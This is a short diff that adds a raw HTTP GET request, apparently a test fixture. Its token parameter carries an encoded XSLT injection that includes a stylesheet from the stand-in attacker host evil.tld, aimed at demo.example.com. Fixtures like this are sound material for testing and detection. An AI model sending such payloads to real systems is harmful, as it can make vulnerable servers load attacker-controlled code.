@@ -1,0 +1,4 @@
+GET /a?token=%26lt;xsl:include%20href%3D%26quot;http://evil.tld/x.xsl%26quot;/%26gt; HTTP/1.1
+Host: demo.example.com
+Connection: close
+
